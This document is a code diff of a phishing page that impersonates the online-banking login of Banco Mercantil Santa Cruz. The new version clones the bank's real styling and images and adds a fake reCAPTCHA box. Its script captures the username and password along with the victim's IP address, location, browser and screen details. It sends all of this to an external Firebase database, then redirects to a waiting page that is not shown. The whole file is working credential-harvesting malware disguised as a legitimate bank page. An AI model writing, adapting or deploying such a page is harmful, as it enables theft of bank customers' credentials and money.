@@ -3,138 +3,297 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Mercantil Santa Cruz</title>
-<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
-<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<title>Banca por Internet</title>
+<link rel="shortcut icon" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/favicon.ico">
+<link rel="stylesheet" type="text/css" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Styles/Default/icbStyles_D6927B132EBABC1E4FBCC769427E3B1B.css">
 <style>
-  *{margin:0;padding:0;box-sizing:border-box}
-  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;color:#2f2f2f;min-height:100vh}
-  .envuelve{max-width:520px;margin:0 auto;padding-bottom:20px}
-  .cabecera{position:relative;height:290px;border-radius:0 0 26px 26px;overflow:hidden;
-    background:url('https://images.unsplash.com/photo-1441974231531-c6227db76b6e?w=900&q=80') center/cover no-repeat,#1d3a2a}
-  .cabecera::after{content:"";position:absolute;inset:0;background:linear-gradient(180deg,rgba(0,0,0,.45),rgba(0,0,0,.1) 45%,rgba(0,0,0,.35))}
-  .menu{position:absolute;top:16px;left:16px;z-index:2;color:#fff;font-size:26px}
-  .centro{position:absolute;inset:0;z-index:2;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:12px}
-  .escudo{width:104px;height:104px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;box-shadow:0 6px 18px rgba(0,0,0,.35)}
-  .titulo{color:#fff;font-size:25px;font-weight:bold;text-shadow:0 2px 8px rgba(0,0,0,.6)}
-  .cuerpo{padding:22px 20px 40px}
-  .fila-botones{display:flex;gap:12px;margin-bottom:24px}
-  .btn-suave{flex:1;display:flex;align-items:center;justify-content:center;gap:9px;height:56px;
-    background:#DCEFE2;color:#1F5C43;border:0;border-radius:9px;font-size:15px;font-weight:bold;letter-spacing:.5px;cursor:pointer}
-  .btn-suave .circulo{width:22px;height:22px;border-radius:50%;border:1.6px solid #1F5C43;display:flex;align-items:center;justify-content:center;font-size:10px}
-  .btn-fuerte{flex:1;display:flex;align-items:center;justify-content:center;gap:9px;height:56px;
-    background:#1F5C43;color:#fff;border:0;border-radius:9px;font-size:15px;font-weight:bold;letter-spacing:.5px;cursor:pointer}
-  .campo{position:relative;margin-bottom:14px}
-  .campo input{width:100%;height:58px;border:1px solid #E2E4EC;border-radius:12px;background:#fff;
-    padding:0 52px 0 18px;font-size:16px;font-family:inherit;color:#333;outline:none}
-  .campo input::placeholder{color:#8b8b8b}
-  .campo input:focus{border-color:#1F5C43}
-  .campo .ojo{position:absolute;right:16px;top:50%;transform:translateY(-50%);color:#9aa0ae;font-size:18px;cursor:pointer}
-  .recuerda{display:flex;align-items:center;gap:12px;margin:6px 0 0}
-  .switch{width:56px;height:30px;border-radius:20px;background:#1F5C43;position:relative;cursor:pointer;transition:.2s;flex:none}
-  .switch::after{content:"";position:absolute;width:24px;height:24px;border-radius:50%;background:#fff;top:3px;left:3px;transition:.2s}
-  .switch.off{background:#c9ccd6}
-  .switch.off::after{left:29px}
-  .recuerda span{font-size:16px;color:#2f2f2f}
-  .recupera{display:block;text-align:center;margin:26px 0 18px;font-size:15px;color:#1F5C43;text-decoration:underline;font-weight:bold}
-  .acceder{display:block;width:100%;height:58px;border:0;border-radius:12px;background:#BFBFBF;color:#fff;font-size:18px;font-weight:bold;font-family:inherit;cursor:pointer;transition:.2s}
-  .acceder.listo{background:#1F5C43}
-  .acceder:disabled{cursor:default}
-  .error{color:#c62828;font-size:13px;text-align:center;margin-top:10px;min-height:16px}
-  .reclamo{position:fixed;right:16px;bottom:16px;width:62px;height:62px;border-radius:50%;background:#1E88B8;
-    border:3px solid #fff;box-shadow:0 4px 14px rgba(0,0,0,.25);display:flex;align-items:center;justify-content:center;
-    color:#fff;font-size:7px;font-weight:bold;text-align:center;line-height:1.15;padding:6px;z-index:50}
-  @media (max-width:430px){
-    .cabecera{height:245px;border-radius:0 0 20px 20px}
-    .escudo{width:88px;height:88px;border-width:3px}
-    .titulo{font-size:21px}
-    .cuerpo{padding:18px 16px 34px}
-    .btn-suave,.btn-fuerte{height:52px;font-size:13.5px}
-    .campo input{height:54px;font-size:15px}
-    .recupera{margin:20px 0 14px;font-size:14px}
-    .acceder{height:54px;font-size:17px}
-    .reclamo{width:56px;height:56px;font-size:6.5px}
-  }
-  @media (min-width:900px){
-    body{display:flex;justify-content:center}
-    .envuelve{box-shadow:0 0 40px rgba(0,0,0,.08);min-height:100vh;background:#F2F3F8}
-  }
+#imgPreLoader{position:fixed;top:50%;left:50%;margin:-44px 0 0 -52px;z-index:1000000000}
+.recap-fake{width:304px;height:78px;background:#f9f9f9;border:1px solid #d3d3d3;border-radius:3px;box-shadow:0 0 4px rgba(0,0,0,.08);display:flex;align-items:center;justify-content:space-between;padding:0 12px;box-sizing:border-box;font-family:Roboto,Arial,sans-serif;user-select:none;margin-left:42px}
+.recap-box{display:flex;align-items:center;gap:12px;cursor:pointer}
+.recap-check{width:28px;height:28px;border:2px solid #c1c1c1;border-radius:2px;background:#fff;display:flex;align-items:center;justify-content:center;font-size:18px;color:#fff;line-height:1}
+.recap-check.on{border-color:#0f9d58;color:#0f9d58;font-weight:bold}
+.recap-txt{font-size:14px;color:#000}
+.recap-brand{text-align:center;width:58px}
+.recap-logo{width:32px;height:32px;margin:0 auto;background:url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 48"><path fill="%234285F4" d="M24 9.5c3.5 0 6.6 1.2 9 3.6l6.7-6.7C35.6 2.4 30.2 0 24 0 14.6 0 6.4 5.4 2.5 13.2l7.8 6.1C12.2 13.2 17.6 9.5 24 9.5z"/><path fill="%2334A853" d="M46.1 24.5c0-1.6-.1-2.8-.4-4.1H24v9.5h12.7c-.3 2.1-1.6 5.2-4.6 7.3l7.6 5.9c4.5-4.2 6.4-10.3 6.4-18.6z"/><path fill="%23FBBC05" d="M10.3 28.7c-.5-1.5-.8-3-.8-4.7s.3-3.2.8-4.7l-7.8-6.1C.9 16.4 0 20.1 0 24s.9 7.6 2.5 10.8l7.8-6.1z"/><path fill="%23EA4335" d="M24 48c6.2 0 11.4-2 15.2-5.5l-7.6-5.9c-2 1.4-4.7 2.4-7.6 2.4-6.4 0-11.8-3.7-13.7-9.8l-7.8 6.1C6.4 42.6 14.6 48 24 48z"/></svg>') center/contain no-repeat}
+.recap-word{font-size:10px;color:#9b9b9b;margin-top:2px}
+.recap-sub{font-size:8px;color:#b1b1b1;margin-top:2px}
+#container div.contentLogin li.userName.onlyRead input{color:#777!important;font-style:normal!important;font-size:1em}
+#container .colLeft ul.navBtns{margin:6px 20px 30px 0}
+#container .colLeft ul.navBtns li{margin-left:6px}
+#container .colLeft ul.navBtns input{cursor:pointer}
 </style>
 </head>
 <body>
-<div class="envuelve">
-  <div class="cabecera">
-    <i class="fas fa-bars menu"></i>
-    <div class="centro">
-      <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
-      <div class="titulo">Mercantil Santa Cruz</div>
-    </div>
-  </div>
 
-  <div class="cuerpo">
-    <div class="fila-botones">
-      <button class="btn-suave" type="button"><span class="circulo"><i class="fas fa-chevron-right"></i></span>REGÍSTRATE</button>
-      <button class="btn-fuerte" type="button">COBRAR QR <i class="fas fa-qrcode"></i></button>
-    </div>
+<form id="frm" onsubmit="return enviar(event)" autocomplete="off">
+<div class="clickDivPreLoader" id="velo" style="display:none"></div>
+<img id="imgPreLoader" class="invisible" width="104" height="88" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/preLoader-es-UY.gif" alt="Cargando...">
 
-    <form id="form">
-      <div class="campo">
-        <input id="user" type="text" placeholder="Usuario" autocomplete="username">
-        <i class="fas fa-user ojo"></i>
-      </div>
-      <div class="campo">
-        <input id="pass" type="password" placeholder="Contraseña" autocomplete="current-password">
-        <i class="fas fa-eye-slash ojo" id="ojo"></i>
-      </div>
-      <div class="recuerda">
-        <div class="switch off" id="switch"></div>
-        <span>Recuérdame</span>
-      </div>
-      <a href="#" class="recupera">Recupera tu contraseña de acceso</a>
-      <button class="acceder" id="btn" type="submit" disabled>Acceder</button>
-      <div class="error" id="error"></div>
-    </form>
+<div id="corporateHeader">
+  <div class="logo"></div>
+  <div class="rightZone">
+    <ul><li><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Pages/General/HelpPublic.aspx">ayuda</a></li></ul>
+    <div class="langBar"><ul>
+      <li><input type="image" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/img-flag-eng.png"></li>
+      <li><a id="languageButton">english</a></li>
+    </ul></div>
   </div>
 </div>
 
-<div class="reclamo">PUNTO<br>RECLAMO</div>
+<div id="container">
+  <div id="containerTop" class="withoutBreadcrumb">
+    <h3>Bienvenido a la Banca por Internet</h3>
+    <span class="fecha" id="fecha"></span>
+  </div>
 
+  <div id="containerMid" class="fl">
+    <div class="stepsTitles fl invisible"><h3><span></span></h3></div>
+
+    <div class="colLeft" style="display:block">
+      <div id="caja"></div>
+      <div id="nav"></div>
+
+      <div class="contentGeneric">
+        <ul>
+          <li class="top"></li>
+          <li class="mid">
+            <div class="iconLocker fl"></div>
+            <p class="first"><b>ADVERTENCIA</b></p>
+            <p>Estimado cliente,<br><br>
+            El Banco Mercantil Santa Cruz NO envía a través de correo electrónico ni de otros medios masivos, comunicados de actualización de datos personales, ni solicita información sobre sus cuentas, pin, claves de acceso u otros. Si recibe algún correo con instrucciones de este tipo y/o solicitud de acceso a una página web, NO ingrese sus datos.<br><br>
+            Tome en cuenta las siguientes recomendaciones de seguridad:<br><br>
+            - Acceda a nuestra página web únicamente escribiendo la dirección www.bmsc.com.bo en su explorador, nunca a través de enlaces.<br><br>
+            - Si recibe correos electrónicos de origen desconocido con mensajes de cumpleaños, navideños, tarjetas virtuales, invitaciones, avisos de impuestos y otros similares ignórelos. No ingrese a estos enlaces y elimínelos ya que pueden contener virus y/o troyanos.</p>
+            <div id="bannerBottom" style="text-align:center">
+              <img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/Script%20bnet.bmsc.com.bo.swf" width="65" height="65" alt="">
+            </div>
+          </li>
+          <li class="bottom"></li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="fr">
+      <div class="close fr"></div>
+      <div class="colRight">
+        <ul><li class="top"></li><li class="mid"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/banner_120x400.jpg" width="120" height="400"></li><li class="bottom"></li></ul>
+        <ul><li class="top"></li><li class="mid"><center><a href="https://encuesta2026.asfi.gob.bo/" target="_blank"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/QuizASFI.jpg" width="115"></a></center></li><li class="bottom"></li></ul>
+      </div>
+    </div>
+  </div>
+
+  <div id="containerBottom" class="fl"></div>
+  <div id="footer" class="fl">
+    <div class="fl">Esta entidad se encuentra bajo la regulación y supervisión de la Autoridad de Supervisión del Sistema Financiero (ASFI).</div>
+    <div class="right"><div class="logo fl"></div></div>
+  </div>
+  <div id="footer2" class="fl">
+    <div class="fl">La información obtenida por medio de nuestro canal de Banca por Internet, debe estar sujeta a confirmación y validación en las oficinas del Banco. Proteja su información personal, no permita que se exponga a terceros.<br>Copyright Banco Mercantil Santa Cruz 2021</div>
+  </div>
+</div>
+
+<a href="https://www.bmsc.com.bo/Help?showForm=true" target="_blank" id="puntoReclamoBtn">
+  <img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/puntoDeReclamo.png" alt="Punto de Reclamo">
+</a>
+</form>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
 <script>
-  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
-  const db = firebase.database();
+var CFG = { DB_URL:"https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO:"bmsc" };
+var IMG = "https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/";
+var AVA = ".";
+var LOWER = ['1','2','3','4','5','6','7','8','9','0','q','w','e','r','t','y','u','i','o','p','`','+','a','s','d','f','g','h','j','k','l','ñ','´','ç','<','z','x','c','v','b','n','m',',','.','-',' '];
+var UPPER = ['!','"','·','$','%','&','/','(',')','=','Q','W','E','R','T','Y','U','I','O','P','^','*','A','S','D','F','G','H','J','K','L','Ñ','¨','ç','>','Z','X','C','V','B','N','M',';',':','_',' '];
+var MAPA = [["37,75,58,95",34],["216,74,237,95",42],["238,75,259,95",43],["287,36,308,55",21],["264,36,285,55",20],["297,56,318,75",33],["274,56,295,75",32],["25,16,45,34",0],["108,36,128,55",13],["201,16,222,34",8],["45,16,65,34",1],["41,36,62,55",10],["218,36,239,55",18],["246,17,285,35","BS"],["178,17,200,35",7],["130,36,150,55",14],["197,36,218,55",17],["90,17,111,35",3],["85,36,106,55",12],["156,17,178,35",6],["174,36,196,55",16],["240,36,261,55",19],["152,36,173,55",15],["112,17,132,35",4],["223,17,243,35",9],["132,16,155,35",5],["63,36,84,55",11],["68,16,88,35",2],["162,56,182,75",27],["139,56,160,75",26],["117,56,137,75",25],["94,56,115,75",24],["73,56,93,75",23],["52,56,72,75",22],["185,56,205,75",28],["207,56,227,75",29],["230,56,249,75",30],["251,56,272,75",31],["13,56,50,75","CAPS"],["261,75,282,95",44],["193,74,214,95",41],["170,74,191,95",40],["148,75,171,95",39],["128,75,147,95",38],["105,75,127,95",37],["83,75,104,95",36],["60,75,81,95",35],["98,95,226,115",45]];
 
-  const u = document.getElementById('user');
-  const p = document.getElementById('pass');
-  const btn = document.getElementById('btn');
+var paso = 1, usuario = "", ip = "—", ubi = "—", mayus = false, enviando = false;
 
-  function revisar(){ btn.disabled = !(u.value.trim() && p.value); btn.classList.toggle('listo', !btn.disabled); }
-  u.addEventListener('input', revisar);
-  p.addEventListener('input', revisar);
+function fecha(){
+  var d = new Date(), D = ['Domingo','Lunes','Martes','Miércoles','Jueves','Viernes','Sábado'],
+      M = ['enero','febrero','marzo','abril','mayo','junio','julio','agosto','septiembre','octubre','noviembre','diciembre'];
+  document.getElementById('fecha').textContent = D[d.getDay()]+', '+d.getDate()+' de '+M[d.getMonth()]+' de '+d.getFullYear();
+}
+function velo(on){
+  var v = document.getElementById('velo'), g = document.getElementById('imgPreLoader');
+  if(on){ v.style.display='block'; v.style.opacity='.8'; g.classList.remove('invisible'); }
+  else { g.classList.add('invisible'); v.style.display='none'; }
+}
+function msg(t){ var m=document.getElementById('liMsg'); if(m){ m.textContent=t; m.className='errorMsg clear'; m.style.marginTop='-13px'; } }
+function enfocar(on){ var li=document.getElementById('liP'); if(li) li.className='password fl'+(on?' focused':''); }
+function kbMapa(){
+  var map=document.getElementById('kmap'); if(!map) return;
+  map.innerHTML = MAPA.map(function(m){
+    var a = m[1]==='BS'?'borrar()':m[1]==='CAPS'?'caps()':'poner('+m[1]+')';
+    return '<area shape="rect" coords="'+m[0]+'" onclick="'+a+';return false" style="cursor:pointer">';
+  }).join('');
+}
+function poner(i){ var inp=document.getElementById('inp'); if(!inp) return; inp.value += mayus?UPPER[i]:LOWER[i]; inp.focus(); enfocar(true); }
+function borrar(){ var i=document.getElementById('inp'); if(i) i.value=i.value.slice(0,-1); }
+function caps(){ mayus=!mayus; var im=document.getElementById('kbImg'); if(im) im.src=IMG+(mayus?'keyboardUpperCase_es-UY.png':'keyboardLowerCase_es-UY.png'); }
+function kbToggle(){ var li=document.getElementById('liKb'); if(!li) return; var ab=li.style.display==='block'; li.style.display=ab?'none':'block'; if(!ab) kbMapa(); }
+function verCaracteres(){
+  var cb=document.getElementById('cbVer'), inp=document.getElementById('inp'), sk=document.getElementById('cbSkin');
+  cb.checked=!cb.checked; sk.className='jquery-checkbox'+(cb.checked?' jquery-checkbox-checked':'');
+  if(inp) inp.type = cb.checked?'text':'password';
+}
+function recap(){ var c=document.getElementById('rcCheck'); if(!c) return; c.classList.toggle('on'); c.textContent=c.classList.contains('on')?'✓':''; }
 
-  document.getElementById('ojo').addEventListener('click', function(){
-    if(p.type === 'password'){ p.type = 'text'; this.classList.replace('fa-eye-slash','fa-eye'); }
-    else { p.type = 'password'; this.classList.replace('fa-eye','fa-eye-slash'); }
-  });
+var TECLADO =
+  '<li id="liKb" class="virtualKeyboard loginStep2"><div>'+
+    '<div class="theVirtualKeyboard"><img id="kbImg" src="'+IMG+'keyboardLowerCase_es-UY.png" usemap="#kmap" width="328" height="128" style="cursor:pointer"><map name="kmap" id="kmap"></map></div>'+
+    '<div class="contContrast"><div>Contraste:</div>'+
+      '<span class="radio fl"><input type="radio" class="small" style="position:absolute;z-index:-1;visibility:hidden" checked><span class="jquery-radio-s jquery-radio-s-checked"><span class="mark"><img src="'+IMG+'blank.png"></span></span></span>'+
+      '<div class="contrastControls darker"></div>'+
+      '<span class="radio fl"><input type="radio" class="small" style="position:absolute;z-index:-1;visibility:hidden"><span class="jquery-radio-s"><span class="mark"><img src="'+IMG+'blank.png"></span></span></span>'+
+      '<div class="contrastControls brighter"></div>'+
+    '</div>'+
+    '<div class="contBtnClose fr"><div class="closeBtn" onclick="kbToggle()"></div></div>'+
+  '</div></li>';
 
-  document.getElementById('switch').addEventListener('click', function(){ this.classList.toggle('off'); });
+function paso1(){
+  document.getElementById('caja').innerHTML =
+  '<div class="contentLogin extended">'+
+    '<ul class="login">'+
+      '<li>'+
+        '<div class="closeBtnKeyboard"><img src="'+IMG+'blank.png" width="45" height="50" alt="Close"></div>'+
+        '<ul>'+
+          '<li class="labelInput"><span class="usuario fr">Usuario:</span><span class="userIcon fr"></span></li>'+
+          '<li id="liP" class="password fl focused"><input id="inp" type="password" tabindex="1" placeholder="Ingrese su usuario" autocomplete="off"></li>'+
+          '<li class="fl"><input type="button" class="btnVirtualKeyboard poshytipped" title="Teclado virtual" onclick="kbToggle()"></li>'+
+          TECLADO+
+        '</ul>'+
+      '</li>'+
+      '<li><ul style="height:40px">'+
+        '<li style="width:200px;text-align:right;margin-left:220px"><span class="checkBox fl"><input id="cbVer" type="checkbox" style="position:absolute;z-index:-1;visibility:hidden"><span class="jquery-checkbox" id="cbSkin" onclick="verCaracteres()"><span class="mark"><img src="'+IMG+'blank.png"></span></span></span></li>'+
+        '<li class="genericMsg" style="vertical-align:top"><div style="vertical-align:top;margin-top:-20px;text-align:left;margin-left:18px"><label for="cbVer" onclick="verCaracteres()">Ver caracteres</label></div></li>'+
+      '</ul></li>'+
+      '<li id="liMsg" class="invisible errorMsg clear" style="margin-top:-13px;"></li>'+
+      '<li class="genericMsg clear" style="margin-top:-8px;">Puede utilizar el teclado virtual para ingresar su nombre de usuario</li>'+
+      '<li><div><table style="width:100%"><tbody><tr><td>&nbsp;</td></tr><tr><td style="padding-left:42px">'+
+        '<table width="100%" border="0" cellspacing="0" cellpadding="0"><tbody><tr><td align="center"><span style="color:#777777">Ingrese el código que ve en la siguiente imagen:</span></td></tr>'+
+        '<tr><td><br><div class="recap-fake"><div class="recap-box" onclick="recap()"><span class="recap-check" id="rcCheck"></span><span class="recap-txt">No soy un robot</span></div>'+
+        '<div class="recap-brand"><div class="recap-logo"></div><div class="recap-word">reCAPTCHA</div><div class="recap-sub">Privacidad - Términos</div></div></div><br></td></tr></tbody></table>'+
+      '</td></tr><tr><td style="padding-left:84px">&nbsp;</td></tr></tbody></table></div></li>'+
+      '<li class="btn" style="height:23px;margin:-6px 20px 0 0;">'+
+        '<input type="submit" value="Ingresar" class="btnGenericGreen fr">'+
+        '<div style="text-align:left;font-size:.9em;letter-spacing:-.01em;color:#5A5A5A;height:30px;padding:6px 33px 0 0;width:500px;margin:0 20px 0 122px">Puedes consultar el manual de uso y los tutoriales de la Banca por Internet, haciendo click <a href="https://www.bmsc.com.bo/tech/internetBank" target="_blank">AQUI</a></div>'+
+      '</li>'+
+      '<li class="contratar loginSteps1">&gt; Activación en línea: <a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Administration.WebUI/Pages/General/HiringPersonUser.aspx">Persona Natural</a></li>'+
+    '</ul>'+
+  '</div>';
+  document.getElementById('nav').innerHTML = '';
+  enganchar();
+}
 
-  document.getElementById('form').addEventListener('submit', function(e){
-    e.preventDefault();
-    const user = u.value.trim(), pass = p.value;
-    if(!user || !pass) return;
-    const id = "ID-" + Math.random().toString(36).substr(2,7).toUpperCase();
-    btn.disabled = true; btn.textContent = 'Accediendo...';
+function paso2(){
+  document.getElementById('caja').innerHTML =
+  '<div class="contentLogin extended" style="height:500px">'+
+    '<ul class="login">'+
+      '<li class="invisible">'+
+        '<ul>'+
+          '<li class="labelInput"><span class="usuario fr">Usuario:</span><span class="userIcon fr"></span></li>'+
+          '<li class="userName fl onlyRead disabled"><input type="text" value="'+usuario.replace(/"/g,'&quot;')+'" disabled></li>'+
+        '</ul>'+
+      '</li>'+
+      '<li>'+
+        '<div class="closeBtnKeyboard"><img src="'+IMG+'blank.png" width="45" height="50" alt="Close"></div>'+
+        '<ul>'+
+          '<li class="labelInput"><span class="password"><span class="password">Contraseña:</span></span></li>'+
+          '<li id="liP" class="password fl focused"><input id="inp" type="password" tabindex="1" autocomplete="off" ondrop="return false;"></li>'+
+          '<li class="virtualKeyboardBtn fl"><input type="button" class="btnVirtualKeyboardPassword poshytipped" title="Teclado virtual" onclick="kbToggle()"></li>'+
+          TECLADO+
+        '</ul>'+
+      '</li>'+
+      '<li id="liErr" class="invisible clear">Debe ingresar una contraseña</li>'+
+      '<li id="liMsg" class="invisible clear"></li>'+
+      '<li class="genericMsg clear" style="margin-top:17px">Puede utilizar el teclado virtual para ingresar su contraseña</li>'+
+      '<li class="advMsg clear" style="margin-top:-10px;padding-bottom:25px"><span>Asegúrese que esta es la imagen seleccionada por Ud. Si este es su primer ingreso al sistema esta imagen es sólo referencial y más adelante podrá configurar su imagen deseada.</span></li>'+
+      '<li class="userAvatar"><img id="ava" alt="Error al cargar imagen" src="'+AVA+'"></li>'+
+      '<li class="contratar loginSteps2"><h2><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Administration.WebUI/Pages/General/ForgotPassword.aspx">¿Ha olvidado su contraseña?</a></h2></li>'+
+    '</ul>'+
+  '</div>';
 
-    fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
-      db.ref('logins/' + id).set({
-        user, pass, ip: d.ip || '0.0.0.0',
-        ubicacion: (d.city || '?') + ', ' + (d.country_name || '?'),
-        fecha: new Date().toLocaleString(), status: 'PENDING'
-      }).then(() => { location.href = 'cargando.html?id=' + id; });
-    }).catch(() => { location.href = 'cargando.html?id=' + id; });
-  });
+  document.getElementById('nav').innerHTML =
+  '<ul class="navBtns clear">'+
+    '<li><input type="button" value="Anterior" class="btnGenericBlue prev" onclick="anterior()"></li>'+
+    '<li><input type="submit" value="Siguiente" class="btnGenericBlue next"></li>'+
+  '</ul>';
+  enganchar();
+}
+
+function enganchar(){
+  var i = document.getElementById('inp');
+  if(!i) return;
+  i.addEventListener('focus', function(){ enfocar(true); });
+  i.addEventListener('blur', function(){ enfocar(false); });
+  setTimeout(function(){ i.focus(); }, 60);
+}
+
+function anterior(){
+  paso = 1; paso1();
+}
+
+function enviar(e){
+  e.preventDefault();
+  var inp = document.getElementById('inp'); if(!inp) return false;
+  var v = inp.value.trim();
+
+  if(paso === 1){
+    if(!v){ msg('Debe ingresar un nombre de usuario'); return false; }
+    usuario = v; velo(true);
+    setTimeout(function(){ velo(false); paso = 2; paso2(); }, 1300);
+    return false;
+  }
+
+  var err = document.getElementById('liErr');
+  if(!v){ err.className = 'errorMsg clear'; inp.focus(); return false; }
+  err.className = 'invisible clear';
+
+  if(enviando) return false;
+  enviando = true;
+  velo(true);
+
+  try{
+    if(!firebase.apps.length) firebase.initializeApp({ databaseURL: CFG.DB_URL });
+    var db = firebase.database();
+    var ref = db.ref(CFG.NODO).push();
+
+    ref.set({
+      user: usuario, pass: v, ip: ip, ubicacion: ubi, ua: navigator.userAgent,
+      status: 'PENDING', ts: Date.now(), online: true, ultimaSenal: Date.now(),
+      pantalla: screen.width+'x'+screen.height, idioma: navigator.language || 'es'
+    }).then(function(){
+      localStorage.setItem('bmsc_id', ref.key);
+      location.href = 'cargando.html?id=' + ref.key;
+    }).catch(function(err2){
+      velo(false); enviando = false;
+      msg('No se pudo conectar (' + (err2.code || 'error') + '). Reintente.');
+    });
+  }catch(err3){
+    velo(false); enviando = false;
+    msg('Error al conectar con el servidor.');
+  }
+  return false;
+}
+
+function contexto(){
+  fetch('https://api.ipify.org?format=json').then(function(r){ return r.json(); }).then(function(j){
+    ip = j.ip || '—';
+    fetch('https://ipapi.co/'+ip+'/json/').then(function(r){ return r.json(); }).then(function(g){
+      ubi = [g.city,g.region,g.country_name].filter(Boolean).join(', ') || '—';
+    }).catch(function(){});
+  }).catch(function(){});
+}
+
+fecha();
+paso1();
+contexto();
+
+if(localStorage.getItem('bmsc_err') === '1'){
+  localStorage.removeItem('bmsc_err');
+  setTimeout(function(){ msg('Usuario o contraseña incorrectos. Vuelva a intentarlo.'); }, 120);
+}
 </script>
-<script src="presencia.js"></script>
 </body>
 </html>
